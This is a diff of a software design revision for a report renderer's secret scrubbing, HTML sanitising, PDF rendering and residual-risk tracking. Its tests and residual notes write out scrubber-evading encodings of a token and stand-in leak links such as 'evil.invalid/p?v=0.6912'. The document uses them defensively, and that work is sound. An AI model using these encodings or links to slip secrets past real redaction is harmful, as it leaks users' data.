+      `#claim-[a-z][a-z0-9_]*` (M5a.md:4286-4287), 8.3's filter keeps an `href` that does (M5a.md:824-825), and markdown-it
+      decodes it (helpers/parse_link_destination.py:31, :80). So `[it](#claim-&#97;bcdefgh12345678)` gives the HTML and the
+      `.md`'s viewer the href `#claim-abcdefgh12345678` (round 3's probe). It is free text, so the re-check reads it (the
+      lead's ruling on O2), and with it two more texts that `visible_text` does not hold: an image's `#claim-` target, which
+      the neutralised `.md` shows as text while the HTML drops it, and a fence's info string, which the `.md` gives its viewer
+      as `language-<value>` while nh3 drops it from the HTML (renderer.py:286, :314). With the value set, a re-check of
+      `visible_text` alone passed all three (round 3's probe). So `render/markup.py` also gains
+      `markup_text(markdown: str) -> str`: from `report_parser()`'s parse, every attribute value of every token, children and
+      an image's children included (`href`, `src`, `title`, `start`, a cell's `style`), each `fence` token's info string
+      decoded with `unescapeAll` as markdown-it's renderer decodes it, and the `href` and `title` of each entry of
+      `env["references"]` and of `env["duplicate_refs"]` (the lead's ruling on K6: a later definition of a label lands in the
+      second, rules_block/reference.py:176-190, which ruling 16's removal reads too, and this round's probe found its decoded
+      `href` and its `title` there), each on its own line. In round 3's probe it caught all three, a titled link, a titled
+      definition and an unused definition's encoded target, and a clean text gave only its figure alias, `#claim-g` and
+      alignments.
+    - The re-check. After `to_html`, M5-11 compares `scrub_text(t)` with `t`, for `t` the texts below joined with `"\n"`:
+      `visible_text(html)` and `markup_text(<strip_urls' result>)`; the published `.md` read through its own parse,
+      `visible_text(to_html(<the published .md>, verify=None, figures={}, banners=()))` and `markup_text(<the published .md>)`
+      (the lead's ruling on V1); and, where the card carries text (never under `local_only`, M4b.md:874-875), the text M5-11
+      would give `result_t1_card` for that report (M5b-D6, M5b.md:24), built for every report, since a withheld or
+      conflicting first report passes the card to the next (the lead's ruling on 5C2; the live fix's `_write`), read as
+      written (the lead's ruling on 5R1: the card is plain text that no renderer decodes, and the builder only replaces its
+      four patterns with markers and may cut the text shorter, gateway/cards.py:307-317). When they differ it publishes none
+      of that report's `.md`, `.html` and `.pdf`, adds the banner `secret_suspect:<step>.<name>` and appends one
+      `service.degraded {service: renderer, reason: secret_suspect}` with actor `service:publisher`; M5-12's banner list
+      gains it. Round 2's probe: the re-check catches each of the four forms above.
+    - The card at T2 (the lead's rulings on V2 and K4 and on 5R1 with 5F1; amends M4b section 8, M4b.md:870-872, at T2
+      through the lead's next M5b revision, and keeps its "without the section 6.4 Limitations block"). For the first
+      published report the card quotes `strip_urls(<the scrubbed base text>, figures=<the same set>)[0]`, the base text
+      without the 6.2 blocks through the function and the figure set of the published text; then, on the card only, every
+      bare URL of S1's forms (M5a.md:4288), in code spans and code blocks too and a figure's `art://` alias among them (a
+      plain-text card shows no image), becomes `(url removed)`, a marker, not a deletion, so no two parts join into a new
+      literal; then `cards.cut_text` (gateway/cards.py:261-276). Never the base text or `trace_numbers`' output as they are:
+      T1's card quotes the traced body without the block (M4b.md:870-871; the live fix's `_write` quotes `traced[alias][0]`,
+      while its `_files` publishes the block, then that body), and in T2's ungrounded fallback that body is
+      `trace_numbers`' output (M5b.md:179-181), which keeps the link targets and raw HTML `strip_urls` removes from both files
+      (T1's tracer skips http(s) URIs, artifacts/numbers.py:17, :64). The card goes out as plain text scrubbed for the four
+      patterns only (gateway/cards.py:7-8, :307), with link previews off (gateway/outbox_consumer.py:300-301), so its
+      backticks are literal, and a URL in code, which `strip_urls` keeps by design (O4), may be tappable there like any
+      other (5F1; Telegram's URL detection is not verified); hence the marker, on the card only. The re-check reads the
+      card's text (above). As at T1, only a report that was written is quoted (the live fix's `_write`), so a withheld
+      report is never quoted.
+    - What it reads (the lead's rulings on O2, V1 and 5R1). `t` holds both published texts, each decoded as a renderer
+      decodes it: the HTML's text, code and `alt`, its Sources list and Notes block among them (`visible_text(html)`);
+      `strip_urls`' result's targets, titles, list start, alignments, fence info strings and definition targets and titles
+      (`markup_text`); and the published `.md` through its own parse: what a CommonMark viewer shows of it (`visible_text`
+      of its `to_html` render) and its attributes, info strings and definitions (`markup_text`). Those two cover the `.md`
+      by construction, not by an argument about what the neutralisation does (V1). `t` also holds the card's text as
+      written, as the card shows it. The neutralisation's `&lt;` and
+      `!&#91;` show `<` and `![`, so a neutralised image shows its alt and its target or its label: a full-reference image
+      `![B][LABEL]` whose LABEL is defined becomes the text `![B]` and a shortcut link whose text is LABEL, decoded, while
+      `strip_urls`' result and the HTML never show a label, and `env["references"]` keys it case-folded and undecoded
+      (rules_block/reference.py:151, :176-190). V1's probe: `![B][&#x61;bcdefgh12345678]` with that label defined as
+      `#claim-g` passes round 3's `t` unchanged; this round's parse agrees (the image's only target is `#claim-g`, and the
+      label is kept as `&#X61;BCDEFGH12345678`), and the neutralised `.md` renders
+      `<p>![B]<a href="#claim-g">abcdefgh12345678</a></p>`. Outside `t` stay only a link's label in a full reference,
+      `[text][label]`, a definition's own label, which a renderer matches and never shows, and an ordered item's number
+      after the first, which no renderer shows (only `start` is rendered) (5F4 = 5R5); the card's text, which `t` reads as
+      written (5R1), holds those within its cut only in that form. All three are literal text, which M5-11's scrub before
+      `strip_urls` saw, so a secret stays there only in a form no renderer decodes, B-89's class: no scrub sees a value split
+      up or encoded in such a form (B-89 records one, JSON escaping). The 6.2 values join that class: their escaping (ruling
+      16, K1) writes a character reference's `&` as `&amp;`, so `&#x61;bcdefgh12345678` in a deviation's proposed value is
+      shown as written in both files and decoded by no renderer (round 4's probe: escaped, `visible_text`'s formula gave it
+      as written and `scrub_text` left it; raw, it gave `abcdefgh12345678`).
+    - Tests: with `DSA_TEST_TOKEN=abcdefgh12345678` set by monkeypatch (`SECRET_NAME` matches the name, redact.py:71), a
+      markdown holding that value is stored with `[redacted:DSA_TEST_TOKEN]` in its place, and the answer's byte count is the
+      stored body's (M5-5, `tests/agents/test_reporter.py`); with that value set, `to_html` of each of the four forms, and of
+      `![&#97;bcdefgh12345678](<a figures key>)` (F2), gives a `visible_text` that `scrub_text` changes; `to_html` of a link
+      and an image whose titles hold it gives no `title` (O1); `markup_text` of a link and of an image whose target is
+      `#claim-&#97;bcdefgh12345678`, of a fence whose info string is `&#97;bcdefgh12345678`, of a titled link, of a
+      definition with that target and of a second definition of a used label with that target (K6) gives a text that
+      `scrub_text` changes, and of a text holding only a figure alias, a `#claim-g` link and an aligned table one it leaves
+      (M5-5, `tests/render/test_html.py`); an analyst report written with `artifact.write` and holding the literal value
+      publishes `[redacted:DSA_TEST_TOKEN]`. M5-11's encoded cases use the hex reference `&#x61;bcdefgh12345678`, since a
+      tracer cuts the digits of a decimal one (`&#97;` yields the token 97 and `&#x61;` none, artifacts/numbers.py:49-50; V1):
+      one holding it in body text, in a `#claim-` link target, in an image's `#claim-` target or as the label of a
+      full-reference image whose label is defined, `![B][&#x61;bcdefgh12345678]` (V1), on the grounded path and in the
+      ungrounded fallback, publishes none of its three files, names `secret_suspect` and is not quoted on the card; one
+      holding it in a deviation's proposed value publishes it as written, decoded by no renderer (K1's escaping; round 3's C1
+      case, which withheld it, no longer holds); one whose only encoded value is in a link's title publishes its `.md` and
+      HTML without it (O2); an ungrounded report whose base text holds `[d](https://e.invalid/?v=0.6912)` quotes no target
+      on its card (V2, K4); an ungrounded report holding `https://e.invalid/?v=0.6912` in backticks quotes no `e.invalid` on
+      its card (5F1); and the card's text for a report with three warned checks starts with the report's first line, not the
+      Limitations block (5R1) (M5-11); a report holding the literal value is cut from its scrubbed text (M5-4).
+
+26. **Under `local_only` the HTML and the payload stay on the PC; under `redacted` the renders are sent as their report is**
+    (S5, R2; minor; 5R3). Binds M5-11 and M7-5b, through the lead's next M5b revision. Under `local_only`, `filtered_json`
+    returns raw values with secrets scrubbed (R2's probe), so `TapSource.value`, `<name>_verify` and the Sources list hold
+    them. That is right for a report that stays on the PC (M4b-D28), and the publisher sends documents only when the run is
+    not `local_only` (publisher.py:607, :615).
+    - Confirmed by the lead: M5-11 sends `<name>_html` and `<name>_pdf` as Telegram documents only through that gate. Test: a
+      `local_only` T2 publish enqueues no `tg.document`.
+    - Under `redacted` (the lead's erratum, which supersedes the ruling on 5R3): the live fix's round 4 makes `redacted` fail
+      closed as `local_only` does, so the outbox sends no report text and no `tg.document`, and the card names the files
+      kept on the PC (M4b 6.2 step 4 and section 8 as the fix amends them). M5-11's renders go through the same gate and
+      stay on the PC. Test (M5-11): a `redacted` T2 publish enqueues no `tg.document`, its HTML and PDF included. If the
+      owner's decision `redacted-chat` chooses to send some files under `redacted`, a later revision names the kinds, and
+      M5-11's renders of a `report.md` (`report.html`, `report.pdf`) are judged there, never a deliverable a plan declares
+      with either kind (ruling 23 publishes it as `.bin` with a cell's or a model's bytes).
+    - A named residual for M7-5b, recorded in M5b's list: under `local_only` the console serves neither `<name>_verify` nor
+      `<name>_html`; in every case it renders each string of `<name>_verify` as text, and shows `<name>_html` only in an iframe
+      sandboxed without `allow-scripts` and `allow-same-origin`, never inlined into the console's DOM; and it never uses a
+      registered media type as a Content-Type, since a cell chooses it (R2-4; no HTTP reader of artifacts exists at 5f2a741,
+      the gateway reads media types of incoming files only, gateway/handlers.py:323, :414).
+
+### What M5-5 creates and owns
+
+Amends 13's M5-5 row (M5a.md:1240) and its hand-offs (:1246-1250). M5-5 branches from the train's head after M5-2 and its
+follow-up commit (Revision 13's delivery order 6, M5a.md:3344; the routing's M5-2 list), from a tree that holds the live
+fix (the lead's S2 commit, with ruling 20's `artifacts/media.py`) and the pypdf line (ruling 5). Depends on: W0c, M5-2 with
+its follow-up commit, and those two.
+
+**M5-5 owns:**
+- `src/ds_agents/render/__init__.py`: re-exports `render/verify.py`'s names only; imports no other render module (ruling 11).
+- `src/ds_agents/render/verify.py`: `TapSource`, `TapClaim` (with `"partial"`), `ReportVerify` (`banners` defaulted),
+  `verify_payload` with `report`, `judged` (no default), `step_id` and `quotes` normalised, then cut to 1000 characters, or
+  None when they do not normalise (ruling 3), and the anchor pattern from `plan.ir.NAME` (rulings 8 and 11); imports only
+  pydantic, `plan.ir`, `plan.canonical`, `checks.models` and `checks.claims`.
+- `src/ds_agents/render/markup.py`: `to_html`; `sanitize`; `ALLOWED_TAGS` without `html head body title`;
+  `ALLOWED_ATTRIBUTES` with the key `"*"` set empty (ruling 25); the wrapper constant with the charset, CSP and referrer metas
+  (rulings 2 and 24); the `#claim-` pattern from `plan.ir.NAME`, the anchor pattern imported from `render/verify.py`
+  (rulings 8 and 11); the alignment rewrite (ruling 9); the Sources and banner builders (rulings 4 and 19);
+  `unavailable_figures` (ruling 5); `visible_text`, `img` alt text included, and `markup_text` (ruling 25). It parses only
+  through `checks.claims.report_parser` (rulings 16 and 21). No `STYLESHEET_HREF`; no module-level `MarkdownIt`.
+- `src/ds_agents/render/pdf.py`: `to_pdf` with `png_ok` and the PNG-only open first (ruling 20), the gate and the policy
+  (ruling 1), `RenderError` and its five codes and the figure count (ruling 5), the invariant line (ruling 10). It imports
+  `png_ok` from `artifacts/media.py` (not `FIGURE_MAX_PIXELS`, ruling 11), Pillow's `Image` and pypdf.
+- `src/ds_agents/agents/reporter.py`: `RenderArgs(Frozen)`, the `report.render` run with its analysis in a thread (rulings 6,
+  21 and 25) and `register()` (ruling 7).
+- `contracts/schemas/report_verify.v1.json` and `contracts/golden/render.v1.json` (ruling 12).
+- Tests, hermetic (no network, no real LLM): `tests/render/__init__.py`; `tests/render/test_verify.py` (rulings 3, 11 and 12,
+  the schema byte test included); `tests/render/test_html.py` (rulings 2, 4, 5, 8, 9, 12, 13, 16, 19, 21, 24 and 25);
+  `tests/render/test_pdf.py` (rulings 1, 2, 5, 10, 13, 14 and 20); `tests/agents/test_reporter.py` (rulings 6, 7, 21, 22 and
+  25).
+- By hand-over (ruling 22): `engine/orchestrator.py`, `production_deps`' reporter import and its tuple only, M5-11 keeping
+  both lines; and `tests/engine/test_cli_replay.py`, the `wired` fixture's isolation line and its import only (R1-4).
+
+**13's acceptance cell for M5-5, amended.** It becomes the tests the rulings name, file by file as above. Ruling 1's (a) and
+(b) replace "`to_pdf` resolves a figure keyed by the `src` path `to_html` wrote and never the stylesheet `<link>`" and "`to_pdf`
+of a report with a remote image opens no socket ... and embeds a `figures` image"; ruling 10's two subprocesses replace
+"`to_pdf` twice gives equal bytes"; ruling 13's search replaces the sentinel case; no case holds a stylesheet (ruling 2). The
+cell's other items stand: the golden cases, the sanitiser list, the redacted Sources value, `verify=None`, raw HTML as text,
+the anchor links, `report.render`'s declared output and missing anchors, and `verify_payload` validating as `ReportVerify`.
+The whole hermetic suite is green in default order (ruling 22, R1-4).
+
+**The lead, at M5-5's branch point** (ruling 5): pyproject.toml's one line `"pypdf>=7.0.1,<8"` after :25, and uv.lock re-locked
+so that only the project's own entry changes. pyproject.toml and uv.lock stay W0c's and the lead's, not M5-5's.
+
+**Not M5-5's:**
+- `agents/charters/reporter.md` (inherited; its :15-17 already describes the answer, and its :9 on raw HTML is the lead's,
+  ruling 6);
+- `checks/claims.py`'s `REPORT_PARSER` and `report_parser`, and everything else M5-2's merge and its follow-up commit carry
+  in `checks/claims.py`, checks/report.py and `checks/runner.py` (the routing's M5-2 list; rulings 16 and 21);
+- `src/ds_agents/artifacts/media.py` (`png_ok`, `FIGURE_MAX_PIXELS`, `published_as`, `NOTEBOOK_MEDIA`), the notebook filter,
+  the `.md` neutralisation, the CSV rule (round 3 and its next round), the redacted rule (round 4: fail closed), T1's
+  scrub if the lead takes it there, and their tests (the live fix, rulings 16, 20, 23, 25 and 26);
+- M5-4's caller changes, its thread call, the figure set it passes `match_numbers` and its scrub before `match_numbers`
+  (rulings 3, 15, 16, 21 and 25);
+- the publisher's `<name>_html` and `<name>_pdf`; its `strip_urls` call with rule 1's figure set over the 6.2 blocks, their
+  values and check suffixes escaped, then the separator and the base text, the blocks kept when it fails closed, the `.md`
+  it publishes (that result, neutralised), and the published figures it gives `to_html` and `unavailable_figures` (aliases
+  to paths) and `to_pdf` (paths to bytes) (rulings 5, 16 and 17); the `pdf_unavailable`, `figure_unavailable`,
+  `verify_invalid`, `report_unclean` and `secret_suspect` handling with the secret re-check over both files, the `.md`'s
+  own parse and the card's text for every report, and the
+  T2 card's text with its marker (ruling 25), its scrub, the thread calls, the kind table, the CSV rule and the redacted
+  send rule with the renders at T2 (rulings 23 and 26) (M5-11); M5-12's banner list.
+
+**Hand-offs, added to 13's line:** `orchestrator.py`'s two `production_deps` lines: M5-5, then M5-11; the `wired` fixture's
+isolation line in tests/engine/test_cli_replay.py: M5-5; pyproject.toml's pypdf line and the charter's raw-HTML line
+(reporter.md:9): the lead.
+
+### Named residuals and backlog items
+
+- **The lead's routing** (owner the lead):
+  - M5-2's merge and its one follow-up commit on `m5/2`: the list in the routing's M5-2 item at the head of this revision
+    (R1-1, R1-3, F1, F3, F4, O5, K2, K5, K7, 5R2, 5R6); owner M5-2's builder, through the lead; deadline: before M5-5
+    starts.
+  - The live fix (the S2 commit on `sec/publisher-kind`) holds, in `artifacts/media.py`, `png_ok`'s one definition and
+    `FIGURE_MAX_PIXELS = 16_777_216` (ruling 20) and `published_as` with a declared `notebook.ipynb` opaque (ruling 23,
+    R2-2); it registers `<name>_published` with the table's media type (R2-4); its round 2, built with its tests, adds the
+    notebook filter (ruling 23) and the `.md` neutralisation (ruling 16); its round 3, being built, adds the CSV rule as the
+    lead defined it (ruling 23, C4, V3, K3) and the redacted send rule, `REDACTED_SENT` (5R3); its next round replaces
+    that rule, so `redacted` fails closed as `local_only` does (ruling 26, as the erratum amends it), and
+    adds the CSV rule's two cases, a NUL byte and the `sep=` grammar (ruling 23, 5F2 = 5R4), and its two opaque hints, one
+    naming `=` and a first line of exactly `sep=` (ruling 23, 5C1); and, at the lead's choice, it
+    scrubs T1's report text before `trace_numbers`, else B-89 does (ruling 25, R2-1). M5-11 keeps all of it at T2 and
+    extends the redacted send rule with its renders (ruling 26). The one divergence round 3 found (C5, O6), media.py's
+    docstring saying "M5-5 and M5-11 add the renderer's own registrations here", against ruling 23's `report.html` row, is
+    fixed in the worktree as round 4 read it (uncommitted). Deadline: that commit.
+  - The next M5b revision carries M5-11's items (rulings 5, 11, 15, 16, 17, 20, 21, 22, 23, 25 and 26; among them the 6.2
+    blocks first, with their escaping and their fail-closed rule (5F3), the separator after them and the escaped check
+    suffix (6S1), `report_unclean` when the result fails closed (6S2), the re-check over the `.md`'s own parse and the
+    card's text, built for every report (5C2), the T2 card's text, which amends M4b section 8 at T2 and keeps its "without
+    the Limitations block" (5R1), and the redacted renders (5R3)), M5-12's banners (`figure_unavailable`, `verify_invalid`,
+    `report_unclean`, `figure_invalid:<step>.<name>`, `secret_suspect:<step>.<name>`) and M7-5b's residuals (rulings 4 and
+    26); deadline: before M5-11's design check.
+  - How M5-11 writes a `locked` key's own line break as a space in a deviation line's path (ruling 16, 5F3): `prereg_diff`
+    joins its lines with a line break (engine/state.py:335), and engine/state.py is not M5-11's; deadline: the next M5b
+    revision.
+  - The charter's raw-HTML line (reporter.md:9) follows 8.1's new note (ruling 6, F6); deadline: the lead's choice.
+  - M5-5's base holds the live fix, M5-2's follow-up commit and the pypdf line; deadline: before M5-5 starts.
+- **T1's `.md`** (rulings 16, 23 and 25): its markup is settled by the live fix's neutralisation (F1); until the deploy the
+  owner opens `.md` files from the bot only as plain text, and those published before it stay so, whenever the bot sends
+  them (R2-2, C3, V5). Owner the lead; deadline: the deploy (O7). Two exposures stay after the deploy. T1's `.md`, and the
+  card that quotes its traced text (whose own scrub is the patterns only, gateway/cards.py:7-8, :307), keep a secret written
+  in an encoded form, which only a render's re-check catches (ruling 25, R2-1): the lead accepts it as a residual until
+  M5-11 (O7). And T1's links stay (the live fix's rule), so a click sends what a target holds, a number in it included
+  (T1's tracer skips http(s) URIs, artifacts/numbers.py:17, :64; C1); this is the lead's round-2 rule, named here with the
+  same deadline. M5b 6.1 leaves T1 plans unchanged (M5b.md:184-185), so M5-11's design check states how T1's `.md` is
+  covered from then on.
+- **A bare domain** (rulings 16 and 25; V2, K4), beside T1's links: a domain written with no scheme and no `www.`, such as
+  `evil.invalid/p?v=0.6912`, is outside S1's bare-URL forms (M5a.md:4288), so `strip_urls` keeps it, at T2 too, and so does
+  the card's marker (5R1), and a viewer or a chat that linkifies text may make it tappable in the `.md`, the HTML's text or
+  the card. Whether Telegram does so in a plain-text card is not verified. Owner the lead; deadline: M5-11's design check.
+- **A URL in code, in the PDF** (rulings 16 and 25; 5F1, 5R1, 6S3), beside "A bare domain": code spans and code blocks keep
+  their URLs by design (O4: rule 1 and S2 keep code), so the `.md`, the HTML and the PDF hold them as code text. A Markdown
+  viewer and the HTML show them as code, and the card replaces them (ruling 25), but a PDF viewer, or a text viewer showing
+  the `.md`, that links plain text may make one tappable, and a tap sends what it holds, a number in it included. Whether
+  the PDF and text viewers on the PC and the S21 do so is not verified. Owner the lead; deadline: M5-11's design check.
+- **The notebook's markup** (ruling 23, R2-2): until the live fix's deploy (its round 2's notebook filter), the owner opens
+  `.ipynb` files from the bot only as plain text; the stopgap ends with the deploy for the notebooks published after it,
+  and those published before it keep it, whenever the bot sends them (F7, C3, V5). Owner the lead; deadline: the deploy.
+- **CSV formulas** (ruling 23, C4; 5F2 = 5R4, 5C1): until the deploy that holds the whole CSV rule (the live fix's round 3
+  and its next round, which adds the NUL and `sep=` cases and the two opaque hints), the owner opens `.csv` files from the
+  bot only as plain text or with
+  formulas off, and those published before that deploy stay so, whenever the bot sends them (C3, V5). The live fix's CSV
+  round also states how the manifest and the `artifact.published` event name a published CSV whose bytes differ from its
+  CAS original; as round 4 read its worktree (uncommitted), changed bytes are registered as `<name>_published`, as a
+  report's are, so the manifest, `artifact.published` and the document's dedupe key carry their sha256 and the original
+  keeps its own. Owner the lead; deadline: the deploy that holds the whole CSV rule.
+- **mdurl's scheme tables** (ruling 21): each distinct scheme in a parsed text stays a key of mdurl's `HOSTLESS_PROTOCOL` and
+  `SLASHED_PROTOCOL` for the life of the process (_parse.py:80-101); a model-written report can add thousands. Not a thread
+  hazard. Owner the lead; deadline: M5-11's design check, with the total across figures.
+- **The total across figures** (ruling 20): `FIGURE_MAX_PIXELS` bounds one figure; each drawn figure's stream stays to the end
+  (about 5 bytes per pixel for random RGBA pixels), and the publisher holds every figure's bytes. Owner M5-11, at its design
+  check; deadline: before M5-11 passes a figure to `to_pdf` (no shipped reporter step binds one, ruling 17).
+- **A sandboxed renderer** (ruling 20, S1's residual): Pillow and reportlab parse cell bytes in the process that holds the
+  provider keys. Owner the lead; deadline: M5-11's design check.
+- **The Linux image** (rulings 10, 14 and 20): no Docker ran, so ruling 10's determinism test, ruling 14's no-temp-file test and
+  ruling 20's memory measurement have not run in dsa/core. Owner the lead; deadline: M5-11's live acceptance, the first render
+  in the read-only orchestrator.
+- **The live stack's environment** (ruling 10): `.env.orchestrator` must set neither `SOURCE_DATE_EPOCH` nor any `RL_*`
+  variable; no agent reads the env files. Owner the lead, with the owner; deadline: before M5-11's first live render.
+- **S3 in a real viewer** (ruling 24): the published HTML opened from the folder and from Telegram on the S21 shows its figure,
+  and `#claim-` links work in the HTML and the PDF. Owner the lead; deadline: M5b's live row T1.
+- **PDF glyphs** (ruling 14): Armenian or CJK letters render as boxes in the PDF; the HTML is faithful. Owner the lead;
+  deadline: M5's close (keep the named limitation, or add a bundled font under ruling 14's rule).
+- **M7-5b** (rulings 4 and 26): claim text is untraced and rendered as text only; under `local_only` the console serves
+  neither `<name>_verify` nor `<name>_html`; the HTML only in a sandboxed iframe; no registered media type as a Content-Type
+  (R2-4). Owner M7-5b, recorded in M5b's list by the lead; deadline: M7's contract.
+- **The probes' bytecode** (ruling 18): the check's .pyc files under the shared venv's site-packages. Owner the lead;
+  deadline: the next time no process uses the venv.
+- **B-95, evidence relayed by a tool step** (owner the lead; decided in M6's contract, which names the evidence producers;
+  finding B2 of M5-R's follow-up, declined there). M5-2's S7 trusts every tool step's output ("an evidence source resolves only
+  from a run input or a tool step's output", M5a.md:4342-4343), so a tool step that relays bytes, such as an `artifact.write`
+  or a `sandbox.exec` tool step, can pass an agent-made `evidence.json` through as its own output, and claims citing it
+  resolve as evidence. The follow-up kept the frozen text, which allows this. No shipped cookbook has an `evidence.json` or
+  such a tool step (the follow-up's grep of cookbooks/). Revision 16's residual "M6's evidence bundles" (M5a.md:4912-4913)
+  stands beside it. While B-95 is open the Sources list prints an evidence source as `evidence:<sha256>`, never its item id
+  (ruling 19, R2-5); M6's contract settles the item-id grammar too.
+- **B-96, input binding across plan revisions** (owner the lead: a run-engine design check, before M6; finding BR1's root
+  alternative from M5-R's follow-up). `_resolve` binds each input to the latest succeeded or degraded attempt of its
+  producer's step id from any plan revision (engine/runtime.py:545-563, the sort at :554-555; `attempts` holds every
+  revision, engine/program.py:69), while the scheduler reads only the current revision or its lock base
+  (engine/schedule.py:141, :228-229) and leaves a skipped producer's optional input out of the reader's step key (:332-337,
+  :374-377). So after a replan that keeps a step id and skips it, a reader's optional input can bind an older revision's
+  output that its step key leaves out. The follow-up commit fixes BR1 inside S7 only (a bundle counts only from a tool step's
+  attempt in the current revision or its lock base). The root fix, `_resolve` keeping only the scheduler's revisions, changes
+  every input binding, so the design check decides it. Latent: it needs a replan that keeps a step id and skips it.
+- **The drafter's unsettled points**, now: `[figure unavailable]` with no event or banner is settled (ruling 5, the lead);
+  N2 and S1's overlap is settled (ruling 20); one markdown-it instance across threads is settled, with mdurl's caches (ruling
+  21, F3); nothing ran in Docker is the Linux-image item above.
+
+### Verified for this revision
+
+Nothing was written but this text; git was used read-only. No network was used.
+- **Read** (5f2a741 unless named): the drafted section whole; `check_and_reviews.json` (the check's summary, misfit list,
+  open questions and not-verified text; each review's summary, not-verified text and new findings S1, S2 and S5; the
+  drafter's summary); the lead's rulings whole; the follow-up's round-2 findings BR1 and B2; M5a.md:46, :140-143, :159-162,
+  :375-378, :790-869, :1225-1257, :1271-1274, :1448-1452, :1729-1733, :3326-3346, :3569-3698 (Revision 16, the style
+  model), :4279-4345 and :4773-4983; M5b.md:110-240; M4b.md:598-602.
+- **Code read**: artifacts/publisher.py:1-40, :74-82, :146-151, :490-552, :600-621; tools/sandbox_tools.py:72, :95-112,
+  :720-731 (and the grep of :700, :738-742); tools/builtin.py:90-122, :222-234; tools/registry.py:150-160, :186-194;
+  engine/orchestrator.py:250-266, :450-456; engine/runtime.py:222, :545-563, :2156-2165, :2466-2476;
+  engine/schedule.py:136-145, :224-232, :328-340, :370-380; engine/program.py:66-71; checks/models.py:198, :255-263;
+  plan/ir.py:31, :36, :51; redact.py:66-104; logs.py:5-10; compose.yaml:60-115; pyproject.toml:14-26; uv.lock:1-3, :320,
+  :371, :401, :1445-1447, :2001; sandboxd/app.py:134, :187 (grep); tests/engine/test_t1_flow.py:72-79;
+  tests/tools/test_registry.py:32-36, :176-179; cookbooks/stats/ab_test.md:5-8, :132-147; agents/charters/reporter.md:13-28.
+- **Libraries read**: xhtml2pdf files.py:236-372, :640-818; config/resources.py:26-39, :88-92, :140-430; document.py:240-334;
+  xhtml2pdf_reportlab.py:680-1130; default.py:480-484; xhtml2pdf-0.2.28.dist-info/METADATA:43-47; reportlab
+  lib/utils.py:1293-1304, rl_config.py:65-75, rl_settings.py:85-93, pdfbase/pdfdoc.py:2170-2214, pdfgen/canvas.py:975-1004
+  (and the grep of :1003-1020); markdown_it main.py:30-330, ruler.py:76-275, parser_inline.py:50-130,
+  presets/commonmark.py:17-20.
+- **Versions**, from the venv's dist-info folders: xhtml2pdf 0.2.28, reportlab 5.1.0, pypdf 7.0.1, Pillow 13.0.0, nh3 0.3.7,
+  markdown-it-py 4.3.0, mdurl 0.1.2, html5lib 1.1, svglib 2.4.0, lxml 6.1.3. uv.lock pins pypdf 7.0.1 (:1445-1446).
+  pydantic 2.14.2 is the drafter's reading, not re-checked.
+- **git, read-only**: `git diff --stat 5f2a741 milestone/M0` over the cited files: publisher.py, builtin.py, orchestrator.py
+  and compose.yaml are equal; sandbox_tools.py differs only by Revision 9's `CollectKind`; pyproject.toml and uv.lock by M5's
+  four dependencies. A grep of docs/ in the main checkout and in wt_dc5 finds no B-95 to B-99.
+- **Ran** (python -B, `PYTHONDONTWRITEBYTECODE=1`, TMP, TEMP and TMPDIR in the scratchpad's tmp; figures and PDFs in memory;
+  no file written):
+  - ruling 20's memory probe, in four processes (the first one's sampler read no counter; the numbers in ruling 20 are the
+    other three's); in the first two, `tempfile`'s four constructors, `socket.getaddrinfo` and `socket.create_connection` were
+    patched to record, and nothing was recorded;
+  - ruling 5's count probe (pypdf over three renders);
+  - ruling 21's checks: 200 parser builds (0.16 ms each), 200 builds with a short parse (0.59 ms each), the active rule lists,
+    and `__cache__` None after `.enable("table")`, five chains after one parse.
+- **The draft's code facts**: kept. Re-read and right: files.py:253-270, :338-365, :670-676, :771-773;
+  config/resources.py:31-34, :198, :207-238, :270-272, :407-421; document.py:252, :317-325; xhtml2pdf_reportlab.py:808-839,
+  :959-973, :1049-1055; default.py:482; reportlab lib/utils.py:1293-1304 and rl_config.py:65-75; rl_settings.py:85;
+  compose.yaml:82, :109; runtime.py:222, :2158, :2163-2164, :2466-2475; checks/models.py:198, :255-263; plan/ir.py:31, :36,
+  :51; tools/registry.py:156-157, :190-192; orchestrator.py:261-263; publisher.py:78-80, :148-150, :494-507, :539,
+  :548-549, :607, :615-619; redact.py:71, :97-103; logs.py:7-9; stats/ab_test.md:6-7, :134-146. None was wrong. Two were
+  refined: xhtml2pdf's SVG test also fires on white space, a byte-order mark, the gzip magic or an svg media type
+  (xhtml2pdf_reportlab.py:968-973), and the loop also runs a probes task (orchestrator.py:453). Ruling 7's guard sits at
+  tools/builtin.py:229, called at :233 (R1-9).
+- **The review pass** (R1-1 to R2-7; read-only, nothing written but this text, no network):
+  - Read: this text whole; M5a.md:455-500, :800-870, :1168-1190, :2255-2285, :3966-3982, :4275-4300, :4965-4983;
+    M5b.md:176-190, :216-232; M4a.md:510-517; check_and_reviews.json's role labels (:3, :248, :535, :815); cli_replay.py:123-146;
+    tests/engine/test_cli_replay.py:7-24, :108-150; tests/engine/test_cli_replay_m4b.py:9-42, :85-150;
+    tests/engine/test_t1_flow.py:72-130; tests/conftest.py:13-30, :105-112; tests/tools/test_registry.py:28-36, :164-180;
+    tools/builtin.py:90-122, :222-234; plan/ir.py:28-52, :118-128, :205-214, and milestone/M0's :121-125 (`git show`);
+    engine/runtime.py:220-223, :1749-1752, :2216-2244, :2693-2696; engine/orchestrator.py:255-266, :450-456;
+    engine/substrate_reconciler.py:15-21; artifacts/publisher.py:74-82, :146-151, :415-430, :490-625;
+    artifacts/notebook.py:45-75; kernel_agent/outputs.py:160-176; tools/sandbox_tools.py:95-110, :640-650; redact.py:60-110;
+    agents/charters/reporter.md:10-32; skills/stats.test_selection/checks/hypothesis_checks.py:25-45; pyproject.toml:76-88;
+    greps of artifacts/numbers.py, gateway/handlers.py and the cookbooks' report writers. Libraries: xhtml2pdf files.py:30-175,
+    :324-370, :730-775, parser.py:1884-1898, document.py:44-60, :250-258, xhtml2pdf_reportlab.py:806-842; PIL
+    Image.py:408-500, :3640-3722; markdown_it rules_block/reference.py:155-195.
+  - Ran (python -B, as above; nothing written): markdown-it-py timings of each S1 run at 20,000 and 200,000 characters, html
+    on and off; the blockquote `html_inline` probe and the table and list maps; the entity-decoding probe; xhtml2pdf's spill
+    probe (`STRATEGIES` replaced in memory); Pillow's fall-through probe; R2-1's four forms through wt_dc5's `scrub_text`,
+    markdown-it, nh3 and `visible_text`'s formula.
+  - git, read-only: `git diff --stat 5f2a741 milestone/M0` over publisher.py, notebook.py, kernel_agent/outputs.py and
+    cookbooks/ (only four cookbooks differ, in their grant lines and versions); `git show` of milestone/M0's plan/ir.py.
